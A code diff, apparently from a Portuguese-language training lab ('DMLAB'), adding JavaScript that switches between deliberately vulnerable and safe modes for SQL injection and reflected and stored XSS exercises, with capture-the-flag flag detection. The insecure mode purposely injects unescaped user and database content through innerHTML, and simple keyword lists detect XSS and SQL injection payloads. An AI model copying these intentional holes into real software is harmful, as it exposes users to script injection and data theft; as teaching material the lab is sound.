+      
+      if (toggleExplicacaoBtn && explicacaoCard) {
+        toggleExplicacaoBtn.addEventListener('click', function(e) {
+          e.preventDefault();
+          e.stopPropagation();
+          
+          if (explicacaoCard.classList.contains('d-none')) {
+            explicacaoCard.classList.remove('d-none');
+            this.classList.remove('btn-outline-info');
+            this.classList.add('btn-info');
+          } else {
+            explicacaoCard.classList.add('d-none');
+            this.classList.remove('btn-info');
+            this.classList.add('btn-outline-info');
+          }
+        });
+      }
+
+      // ============================================
+      // Handler para toggle da explicação SQL
+      // ============================================
+      const toggleExplicacaoSQLBtn = document.getElementById('toggleExplicacaoSQL');
+      const explicacaoSQLCard = document.getElementById('explicacaoSQLCard');
+      
+      if (toggleExplicacaoSQLBtn && explicacaoSQLCard) {
+        toggleExplicacaoSQLBtn.addEventListener('click', function(e) {
+          e.preventDefault();
+          e.stopPropagation();
+          
+          if (explicacaoSQLCard.classList.contains('d-none')) {
+            explicacaoSQLCard.classList.remove('d-none');
+            this.classList.remove('btn-outline-info');
+            this.classList.add('btn-info');
+          } else {
+            explicacaoSQLCard.classList.add('d-none');
+            this.classList.remove('btn-info');
+            this.classList.add('btn-outline-info');
+          }
+        });
+      }
+
+      // ============================================
+      // Toggle de versão segura
+      // ============================================
+      const safeToggle = document.getElementById('safeToggle');
+      const formInserir = document.getElementById('formInserir');
+      const formBuscar = document.getElementById('formBuscar');
+      console.log('formBuscar encontrado:', formBuscar);
+      const badgeBuscar = document.getElementById('badgeBuscar');
+      const badgeXss = document.getElementById('badgeXss');
+      const modoSeguroExplicacao = document.getElementById('modoSeguroExplicacao');
+      const modoInseguroExplicacao = document.getElementById('modoInseguroExplicacao');
+      const modoSeguroSQL = document.getElementById('modoSeguroSQL');
+      const modoInseguroSQL = document.getElementById('modoInseguroSQL');
+
+      function applySafeModeUI(isSafe) {
+        if (formInserir) {
+          formInserir.action = isSafe ? 'inserir_seguro.php' : 'inserir.php';
+        }
+        // formBuscar não precisa de action pois usa AJAX
+        if (badgeBuscar) {
+          badgeBuscar.className = 'badge rounded-pill ' + (isSafe ? 'text-bg-success' : 'text-bg-danger');
+          badgeBuscar.textContent = isSafe ? 'Seguro' : 'Inseguro';
+        }
+        if (badgeXss) {
+          badgeXss.className = 'badge rounded-pill ' + (isSafe ? 'text-bg-success' : 'text-bg-danger');
+          badgeXss.textContent = isSafe ? 'Seguro' : 'Inseguro';
+        }
+        const badgeComments = document.getElementById('badgeComments');
+        if (badgeComments) {
+          badgeComments.className = 'badge rounded-pill ' + (isSafe ? 'text-bg-success' : 'text-bg-danger');
+          badgeComments.textContent = isSafe ? 'Seguro' : 'Inseguro';
+        }
+        // Mostrar explicação adequada para XSS
+        if (modoSeguroExplicacao && modoInseguroExplicacao) {
+          if (isSafe) {
+            modoSeguroExplicacao.classList.remove('d-none');
+            modoInseguroExplicacao.classList.add('d-none');
+          } else {
+            modoSeguroExplicacao.classList.add('d-none');
+            modoInseguroExplicacao.classList.remove('d-none');
+          }
+        }
+        // Mostrar explicação adequada para SQL
+        if (modoSeguroSQL && modoInseguroSQL) {
+          if (isSafe) {
+            modoSeguroSQL.classList.remove('d-none');
+            modoInseguroSQL.classList.add('d-none');
+          } else {
+            modoSeguroSQL.classList.add('d-none');
+            modoInseguroSQL.classList.remove('d-none');
+          }
+        }
+      }
+
+      if (safeToggle) {
+        safeToggle.addEventListener('change', function () {
+          applySafeModeUI(this.checked);
+          // Re-renderizar a saída XSS quando alternar
+          if (typeof renderXss === 'function') {
+            renderXss();
+          }
+        });
+      }
+
+      // Toggle exibição do formulário de criação de usuário
+      const toggleCriarUsuarioBtn = document.getElementById('toggleCriarUsuario');
+      if (toggleCriarUsuarioBtn && formInserir) {
+        toggleCriarUsuarioBtn.addEventListener('click', function () {
+          const isHidden = formInserir.classList.contains('d-none');
+          if (isHidden) {
+            formInserir.classList.remove('d-none');
+            formInserir.setAttribute('aria-hidden', 'false');
+            this.textContent = 'Fechar';
+            this.classList.remove('btn-outline-primary');
+            this.classList.add('btn-outline-light');
+          } else {
+            formInserir.classList.add('d-none');
+            formInserir.setAttribute('aria-hidden', 'true');
+            this.textContent = 'Criar usuário';
+            this.classList.remove('btn-outline-light');
+            this.classList.add('btn-outline-primary');
+          }
+        });
+      }
+
+      // Estado inicial: vulnerável (toggle desligado)
+      applySafeModeUI(false);
+      
+      // Se a URL tiver ?nome=, abrir a aba XSS (após Bootstrap carregar)
+      window.addEventListener('load', function() {
+        const paramsOnLoad = new URLSearchParams(window.location.search);
+        if (paramsOnLoad.has('nome')) {
+          const xssTabBtn = document.querySelector('#vulnTabs button[data-bs-target="#xss"]');
+          if (xssTabBtn && typeof bootstrap !== 'undefined') { 
+            new bootstrap.Tab(xssTabBtn).show(); 
+          }
+        }
+      });
+
+      // Ao enviar o formulário da aba XSS, mantém a aba ativa após reload (sem reload neste caso)
+      const xssForm = document.querySelector('#xss form');
+      if (xssForm) {
+        xssForm.addEventListener('submit', function (e) {
+          e.preventDefault();
+          const nomeInputForm = document.getElementById('nomeXss');
+          const url = new URL(window.location.href);
+          const isSafe = !!(safeToggle && safeToggle.checked);
+          if (isSafe) {
+            if (nomeInputForm && nomeInputForm.value) {
+              url.searchParams.set('nome', nomeInputForm.value);
+            } else {
+              url.searchParams.delete('nome');
+            }
+          } else {
+            // Em modo vulnerável, não deixar payload na URL
+            url.searchParams.delete('nome');
+          }
+          history.replaceState(null, '', url.toString());
+          // Mantém visualmente a aba XSS ativa sem alterar hash
+          const xssTabBtn = document.querySelector('#vulnTabs button[data-bs-target="#xss"]');
+          if (xssTabBtn) {
+            new bootstrap.Tab(xssTabBtn).show();
+          }
+          // Re-renderiza sem reload
+          if (typeof renderXss === 'function') {
+            renderXss();
+          }
+          // Exibe o alerta divertido toda vez que enviar payload XSS em modo seguro
+          const detectAlert = document.getElementById('xssDetectAlert');
+          if (isSafe && detectAlert && nomeInputForm && nomeInputForm.value.trim()) {
+            // Detectar possíveis payloads XSS
+            const xssPattern = /(<script\b|onerror\s*=|onload\s*=|javascript:|<img\b|<iframe\b|<svg\b|<object\b|<embed\b)/i;
+            if (xssPattern.test(nomeInputForm.value)) {
+              // Remove classes que ocultam o alerta
+              detectAlert.classList.remove('d-none');
+              // Força a exibição do alerta (mesmo se foi fechado antes)
+              detectAlert.classList.add('show');
+              detectAlert.style.display = 'block';
+            } else {
+              // Se não for XSS, oculta o alerta
+              detectAlert.classList.add('d-none');
+              detectAlert.classList.remove('show');
+              detectAlert.style.display = 'none';
+            }
+          } else if (detectAlert) {
+            // Oculta o alerta se não estiver em modo seguro ou sem conteúdo
+            detectAlert.classList.add('d-none');
+            detectAlert.classList.remove('show');
+            detectAlert.style.display = 'none';
+          }
+        });
+      }
+
+      // ============================================
+      // Funcionalidade de busca SQL com AJAX
+      // ============================================
+      const resultadosBusca = document.getElementById('resultadosBusca');
+      const loadingBusca = document.getElementById('loadingBusca');
+      const conteudoResultados = document.getElementById('conteudoResultados');
+
+      if (formBuscar) {
+        console.log('Formulário de busca encontrado');
+        formBuscar.addEventListener('submit', function(e) {
+          e.preventDefault();
+          console.log('Formulário submetido');
+          
+          const nomeInput = document.getElementById('nome');
+          const nome = nomeInput.value.trim();
+          console.log('Nome buscado:', nome);
+          
+          if (!nome) {
+            alert('Por favor, digite um nome para buscar.');
+            return;
+          }
+
+          // Mostra a área de resultados e loading
+          resultadosBusca.classList.remove('d-none');
+          loadingBusca.classList.remove('d-none');
+          conteudoResultados.innerHTML = '';
+
+          // Determina qual arquivo usar baseado no modo seguro
+          const isSafe = !!(safeToggle && safeToggle.checked);
+          const arquivoBusca = isSafe ? 'buscar_seguro.php' : 'buscar.php';
+          console.log('Arquivo de busca:', arquivoBusca, 'Modo seguro:', isSafe);
+
+          // Faz a requisição AJAX
+          const url = `${arquivoBusca}?nome=${encodeURIComponent(nome)}`;
+          console.log('URL da requisição:', url);
+          
+          fetch(url)
+            .then(response => {
+              console.log('Resposta recebida:', response.status);
+              console.log('Content-Type:', response.headers.get('content-type'));
+              return response.text();
+            })
+            .then(text => {
+              console.log('Resposta em texto:', text);
+              try {
+                const data = JSON.parse(text);
+                console.log('Dados parseados:', data);
+                return data;
+              } catch (e) {
+                console.error('Erro ao fazer parse do JSON:', e);
+                throw e;
+              }
+            })
+            .then(data => {
+              loadingBusca.classList.add('d-none');
+              
+              // Verifica se é modo seguro e se detectou SQL Injection
+              const sqlSafeModeAlert = document.getElementById('sqlSafeModeAlert');
+              const isSafe = !!(safeToggle && safeToggle.checked);
+              const nomeInput = document.getElementById('nome');
+              const nomeQuery = nomeInput.value.trim();
+              
+              // Detecta SQL Injection no modo seguro
+              const isSQLInjection = isSafe && (
+                nomeQuery.includes("'") ||
+                nomeQuery.includes("UNION") ||
+                nomeQuery.includes("SELECT") ||
+                nomeQuery.includes("#") ||
+                nomeQuery.includes("--") ||
+                nomeQuery.includes("/*") ||
+                nomeQuery.includes("*/") ||
+                nomeQuery.includes("OR") ||
+                nomeQuery.includes("AND")
+              );
+              
+              // Mostra mensagem divertida se detectou SQL Injection no modo seguro
+              if (isSQLInjection && sqlSafeModeAlert) {
+                sqlSafeModeAlert.classList.remove('d-none');
+                sqlSafeModeAlert.classList.add('show');
+                sqlSafeModeAlert.style.display = 'block';
+                conteudoResultados.innerHTML = '';
+                return;
+              } else if (sqlSafeModeAlert) {
+                sqlSafeModeAlert.classList.add('d-none');
+                sqlSafeModeAlert.classList.remove('show');
+                sqlSafeModeAlert.style.display = 'none';
+              }
+              
+              if (data.error) {
+                conteudoResultados.innerHTML = `<div class="alert alert-danger">Erro: ${data.error}</div>`;
+                return;
+              }
+              
+              // Verifica se é uma operação de arquivo (INTO OUTFILE)
+              if (data.file_operation) {
+                conteudoResultados.innerHTML = `
+                  <div class="alert alert-warning">
+                    <strong>⚠️ Operação de Arquivo Detectada!</strong><br>
+                    ${data.message}<br>
+                    <small class="text-muted">Query executada: ${data.query}</small>
+                  </div>
+                `;
+                return;
+              }
+
+              if (data.usuarios && data.usuarios.length > 0) {
+                let html = `<p class="text-success mb-3">Encontrados ${data.total} usuário(s):</p>`;
+                html += '<div class="table-responsive"><table class="table table-dark table-striped">';
+                
+                const nomeInput = document.getElementById('nome');
+                const nomeQuery = nomeInput.value.trim();
+                const isSafe = !!(safeToggle && safeToggle.checked);
+                
+                // Detecta se é uma consulta de SQL Injection
+                const isSQLInjection = !isSafe && (
+                  nomeQuery.includes("'") ||
+                  nomeQuery.includes("UNION") ||
+                  nomeQuery.includes("SELECT") ||
+                  nomeQuery.includes("#") ||
+                  nomeQuery.includes("--") ||
+                  nomeQuery.includes("/*") ||
+                  nomeQuery.includes("*/") ||
+                  nomeQuery.includes("OR") ||
+                  nomeQuery.includes("AND")
+                );
+                
+                // Verifica se alguma flag foi encontrada
+                let flagFound = false;
+                data.usuarios.forEach(usuario => {
+                  Object.values(usuario).forEach(valor => {
+                    if (typeof valor === 'string' && valor.includes('{DMLAB}')) {
+                      flagFound = true;
+                    }
+                  });
+                });
+                
+                // Mostra alerta de flag encontrada
+                const flagFoundAlert = document.getElementById('flagFoundAlert');
+                if (flagFound && flagFoundAlert) {
+                  flagFoundAlert.classList.remove('d-none');
+                  flagFoundAlert.classList.add('show');
+                  flagFoundAlert.style.display = 'block';
+                } else if (flagFoundAlert) {
+                  flagFoundAlert.classList.add('d-none');
+                  flagFoundAlert.classList.remove('show');
+                  flagFoundAlert.style.display = 'none';
+                }
+                
+                let colunasParaMostrar = [];
+                if (isSQLInjection) {
+                  // Para SQL Injection, mostra todas as colunas
+                  const primeiroUsuario = data.usuarios[0];
+                  colunasParaMostrar = Object.keys(primeiroUsuario);
+                } else {
+                  // Para consultas normais, mostra apenas NOME e EMAIL
+                  colunasParaMostrar = ['nome', 'email'];
+                }
+                
+                // Cria cabeçalhos
+                html += '<thead><tr>';
+                colunasParaMostrar.forEach(coluna => {
+                  html += `<th>${coluna.toUpperCase()}</th>`;
+                });
+                html += '</tr></thead><tbody>';
+                
+                // Cria linhas com os dados selecionados
+                data.usuarios.forEach(usuario => {
+                  html += '<tr>';
+                  colunasParaMostrar.forEach(coluna => {
+                    html += `<td>${usuario[coluna] || ''}</td>`;
+                  });
+                  html += '</tr>';
+                });
+                
+                html += '</tbody></table></div>';
+                conteudoResultados.innerHTML = html;
+              } else {
+                conteudoResultados.innerHTML = '<div class="alert alert-info">Nenhum resultado encontrado.</div>';
+              }
+            })
+            .catch(error => {
+              console.error('Erro na requisição:', error);
+              loadingBusca.classList.add('d-none');
+              conteudoResultados.innerHTML = `<div class="alert alert-danger">Erro na requisição: ${error.message}</div>`;
+            });
+        });
+      } else {
+        console.error('Formulário de busca não encontrado!');
+      }
+
+      // ============================================
+      // Handler para fechar o alerta SQL seguro
+      // ============================================
+      const closeSqlAlertBtn = document.getElementById('closeSqlAlert');
+      if (closeSqlAlertBtn) {
+        closeSqlAlertBtn.addEventListener('click', function() {
+          const sqlSafeModeAlert = document.getElementById('sqlSafeModeAlert');
+          if (sqlSafeModeAlert) {
+            sqlSafeModeAlert.classList.add('d-none');
+            sqlSafeModeAlert.classList.remove('show');
+            sqlSafeModeAlert.style.display = 'none';
+          }
+        });
+      }
+
+      // ============================================
+      // Handler para fechar o alerta de flag encontrada
+      // ============================================
+      const closeFlagAlertBtn = document.getElementById('closeFlagAlert');
+      if (closeFlagAlertBtn) {
+        closeFlagAlertBtn.addEventListener('click', function() {
+          const flagFoundAlert = document.getElementById('flagFoundAlert');
+          if (flagFoundAlert) {
+            flagFoundAlert.classList.add('d-none');
+            flagFoundAlert.classList.remove('show');
+            flagFoundAlert.style.display = 'none';
+          }
+        });
+      }
+
+      // ============================================
+      // Funcionalidade de inserir usuário com AJAX
+      // ============================================
+      const resultadoInserir = document.getElementById('resultadoInserir');
+      const loadingInserir = document.getElementById('loadingInserir');
+      const conteudoResultadoInserir = document.getElementById('conteudoResultadoInserir');
+
+      if (formInserir) {
+        formInserir.addEventListener('submit', function(e) {
+          e.preventDefault();
+          console.log('Formulário de inserir submetido');
+          
+          const nome = document.getElementById('nomeIncluir').value.trim();
+          const email = document.getElementById('emailIncluir').value.trim();
+          const senha = document.getElementById('senhaIncluir').value.trim();
+          
+          if (!nome || !email || !senha) {
+            alert('Por favor, preencha todos os campos.');
+            return;
+          }
+
+          // Mostra a área de resultados e loading
+          resultadoInserir.classList.remove('d-none');
+          loadingInserir.classList.remove('d-none');
+          conteudoResultadoInserir.innerHTML = '';
+
+          // Determina qual arquivo usar baseado no modo seguro
+          const isSafe = !!(safeToggle && safeToggle.checked);
+          const arquivoInserir = isSafe ? 'inserir_seguro.php' : 'inserir.php';
+          console.log('Arquivo de inserir:', arquivoInserir, 'Modo seguro:', isSafe);
+
+          // Prepara os dados para envio
+          const formData = new FormData();
+          formData.append('nome', nome);
+          formData.append('email', email);
+          formData.append('senha', senha);
+
+          // Faz a requisição AJAX
+          fetch(arquivoInserir, {
+            method: 'POST',
+            body: formData
+          })
+            .then(response => response.text())
+            .then(text => {
+              console.log('Resposta inserir em texto:', text);
+              try {
+                const data = JSON.parse(text);
+                console.log('Dados inserir parseados:', data);
+                return data;
+              } catch (e) {
+                console.error('Erro ao fazer parse do JSON inserir:', e);
+                throw e;
+              }
+            })
+            .then(data => {
+              loadingInserir.classList.add('d-none');
+              
+              if (data.success) {
+                conteudoResultadoInserir.innerHTML = `
+                  <div class="alert alert-success">
+                    <strong>✅ ${data.message}</strong><br>
+                    <small>Usuário: ${data.usuario.nome} (${data.usuario.email})</small>
+                  </div>
+                `;
+                // Limpa o formulário
+                formInserir.reset();
+              } else {
+                conteudoResultadoInserir.innerHTML = `<div class="alert alert-danger">❌ ${data.error}</div>`;
+              }
+            })
+            .catch(error => {
+              console.error('Erro na requisição inserir:', error);
+              loadingInserir.classList.add('d-none');
+              conteudoResultadoInserir.innerHTML = `<div class="alert alert-danger">❌ Erro na requisição: ${error.message}</div>`;
+            });
+        });
+      }
+
+      // ============================================
+      // Sistema de Comentários (XSS Stored)
+      // ============================================
+      const formComentarios = document.getElementById('formComentarios');
+      const comentariosList = document.getElementById('comentariosList');
+      const refreshCommentsBtn = document.getElementById('refreshComments');
+      const resultadoComentario = document.getElementById('resultadoComentario');
+      const loadingComentario = document.getElementById('loadingComentario');
+      const conteudoResultadoComentario = document.getElementById('conteudoResultadoComentario');
+
+      // Função para carregar comentários
+      function loadComments() {
+        if (!comentariosList) return;
+        
+        comentariosList.innerHTML = `
+          <div class="text-center text-muted">
+            <div class="spinner-border spinner-border-sm" role="status">
+              <span class="visually-hidden">Carregando...</span>
+            </div>
+            <span class="ms-2">Carregando comentários...</span>
+          </div>
+        `;
+        
+        // Determina qual arquivo usar baseado no modo seguro
+        const isSafe = !!(safeToggleEl && safeToggleEl.checked);
+        const arquivoComentarios = isSafe ? 'comentarios_seguro.php' : 'comentarios.php';
+        
+        fetch(arquivoComentarios, {
+          method: 'GET',
+          credentials: 'same-origin'
+        })
+          .then(response => response.json())
+          .then(data => {
+            if (data.success && data.comentarios.length > 0) {
+              let html = '';
+              data.comentarios.forEach(comentario => {
+                const isOwner = currentUserId && parseInt(comentario.usuario_id) === parseInt(currentUserId);
+                const deleteButton = isOwner ? `
+                  <button class="btn btn-sm btn-outline-danger ms-2" 
+                          onclick="deletarComentario(${comentario.id})"
+                          title="Deletar comentário">
+                    <i class="fas fa-trash"></i>
+                  </button>
+                ` : '';
+                
+                html += `
+                  <div class="border border-secondary rounded p-3 mb-3" id="comentario-${comentario.id}">
+                    <div class="d-flex justify-content-between align-items-start mb-2">
+                      <strong class="text-info">${comentario.usuario_nome}</strong>
+                      <div class="d-flex align-items-center">
+                        <small class="text-muted">${comentario.created_at}</small>
+                        ${deleteButton}
+                      </div>
+                    </div>
+                `;
+                
+                // VULNERABILIDADE: Em modo inseguro, renderiza HTML diretamente
+                if (!isSafe) {
+                  html += `<div class="comment-content">${comentario.comentario}</div>`;
+                } else {
+                  // SEGURO: Escapa HTML
+                  html += `<div class="comment-content"></div>`;
+                }
+                
+                html += `</div>`;
+              });
+              
+              comentariosList.innerHTML = html;
+              
+              // Em modo seguro, usa textContent para prevenir XSS
+              if (isSafe) {
+                const commentDivs = comentariosList.querySelectorAll('.comment-content');
+                commentDivs.forEach((div, index) => {
+                  div.textContent = data.comentarios[index].comentario;
+                });
+              }
+              
+            } else {
+              comentariosList.innerHTML = '<div class="text-muted text-center">Nenhum comentário ainda. Seja o primeiro!</div>';
+            }
+          })
+          .catch(error => {
+            comentariosList.innerHTML = '<div class="text-danger text-center">❌ Erro ao carregar comentários</div>';
+          });
+      }
+
+      // Função para deletar comentário
+      function deletarComentario(comentarioId) {
+        if (!confirm('Tem certeza que deseja deletar este comentário?')) {
+          return;
+        }
+        
+        const safeToggleEl = document.getElementById('safeToggle');
+        const isSafe = !!(safeToggleEl && safeToggleEl.checked);
+        const arquivoDeletar = isSafe ? 'deletar_comentario_seguro.php' : 'deletar_comentario.php';
+        
+        // Prepara dados para envio
+        const formData = new FormData();
+        formData.append('comentario_id', comentarioId);
+        
+        // Faz requisição para deletar
+        fetch(arquivoDeletar, {
+          method: 'POST',
+          body: formData,
+          credentials: 'same-origin'
+        })
+          .then(response => response.json())
+          .then(data => {
+            if (data.success) {
+              // Remove o comentário da interface
+              const comentarioElement = document.getElementById(`comentario-${comentarioId}`);
+              if (comentarioElement) {
+                comentarioElement.style.transition = 'opacity 0.3s ease';
+                comentarioElement.style.opacity = '0';
+                setTimeout(() => {
+                  comentarioElement.remove();
+                  // Verifica se ainda há comentários
+                  const comentariosList = document.getElementById('comentariosList');
+                  if (comentariosList.children.length === 0) {
+                    comentariosList.innerHTML = '<div class="text-muted text-center">Nenhum comentário ainda. Seja o primeiro!</div>';
+                  }
+                }, 300);
+              }
+              
+              // Mostra mensagem de sucesso
+              showTemporaryMessage('Comentário deletado com sucesso!', 'success');
+              
+            } else {
+              showTemporaryMessage(data.error || 'Erro ao deletar comentário', 'error');
+            }
+          })
+          .catch(error => {
+            console.error('Erro:', error);
+            showTemporaryMessage('Erro ao deletar comentário', 'error');
+          });
+      }
+      
+      // Função auxiliar para mostrar mensagens temporárias
+      function showTemporaryMessage(message, type = 'success') {
+        const alertClass = type === 'success' ? 'alert-success' : 'alert-danger';
+        const messageDiv = document.createElement('div');
+        messageDiv.className = `alert ${alertClass} alert-dismissible fade show position-fixed`;
+        messageDiv.style.cssText = 'top: 20px; right: 20px; z-index: 9999; min-width: 300px;';
+        messageDiv.innerHTML = `
+          ${message}
+          <button type="button" class="btn-close" data-bs-dismiss="alert"></button>
+        `;
+        
+        document.body.appendChild(messageDiv);
+        
+        // Remove automaticamente após 3 segundos
+        setTimeout(() => {
+          if (messageDiv.parentNode) {
+            messageDiv.remove();
+          }
+        }, 3000);
+      }
+
+      // Event listener para o formulário de comentários
+      if (formComentarios) {
+        formComentarios.addEventListener('submit', function(e) {
+          e.preventDefault();
+          
+          const comentarioTexto = document.getElementById('comentarioTexto');
+          const comentario = comentarioTexto.value.trim();
+          
+          if (!comentario) {
+            alert('Por favor, digite um comentário.');
+            return;
+          }
+          
+          // Mostra loading
+          resultadoComentario.classList.remove('d-none');
+          loadingComentario.classList.remove('d-none');
+          conteudoResultadoComentario.innerHTML = '';
+          
+          // Determina qual arquivo usar baseado no modo seguro
+          const isSafe = !!(safeToggleEl && safeToggleEl.checked);
+          const arquivoPublicar = isSafe ? 'publicar_comentario_seguro.php' : 'publicar_comentario.php';
+          
+          // Prepara dados para envio
+          const formData = new FormData();
+          formData.append('comentario', comentario);
+          
+          // Faz requisição para publicar
+          fetch(arquivoPublicar, {
+            method: 'POST',
+            body: formData,
+            credentials: 'same-origin'
+          })
+            .then(response => response.json())
+            .then(data => {
+              loadingComentario.classList.add('d-none');
+              
+              if (data.success) {
+                conteudoResultadoComentario.innerHTML = `
+                  <div class="alert alert-success">
+                    <strong>✅ ${data.message}</strong>
+                  </div>
+                `;
+                // Limpa formulário e recarrega comentários
+                formComentarios.reset();
+                setTimeout(loadComments, 1000);
+                
+                // Verifica se contém payload XSS
+                const xssPattern = /<script\b|onerror\s*=|onload\s*=|javascript:|<img\b|<iframe\b|<svg\b/i;
+                if (!isSafe && xssPattern.test(comentario)) {
+                  setTimeout(() => {
+                    conteudoResultadoComentario.innerHTML += `
+                      <div class="alert alert-warning">
+                        🚨 <strong>XSS STORED DETECTADO!</strong><br>
+                        Este payload ficará permanente e executará toda vez que alguém visualizar os comentários!
+                      </div>
+                    `;
+                  }, 1500);
+                }
+              } else {
+                conteudoResultadoComentario.innerHTML = `<div class="alert alert-danger">❌ ${data.error}</div>`;
+              }
+            })
+            .catch(error => {
+              loadingComentario.classList.add('d-none');
+              conteudoResultadoComentario.innerHTML = `<div class="alert alert-danger">❌ Erro na requisição: ${error.message}</div>`;
+            });
+        });
+      }
+
+      // Event listener para atualizar comentários
+      if (refreshCommentsBtn) {
+        refreshCommentsBtn.addEventListener('click', loadComments);
+      }
+      
+      // Handler para fechar alerta de cookie roubado
+      const closeCookieAlertBtn = document.getElementById('closeCookieAlert');
+      if (closeCookieAlertBtn) {
+        closeCookieAlertBtn.addEventListener('click', function() {
+          const cookieAlert = document.getElementById('cookieStealAlert');
+          if (cookieAlert) {
+            cookieAlert.classList.add('d-none');
+            cookieAlert.classList.remove('show');
+            cookieAlert.style.display = 'none';
+          }
+        });
+      }
+
+      // Carrega comentários na inicialização
+      setTimeout(loadComments, 1000);
+
+      // Renderiza XSS na inicialização (após todos os elementos estarem prontos)
+      renderXss();
+    </script>
+
+    <!-- ✅ OFFLINE: JavaScript local -->
+    <script src="assets/js/bootstrap.bundle.min.js"></script>
+  </body>
+</html>
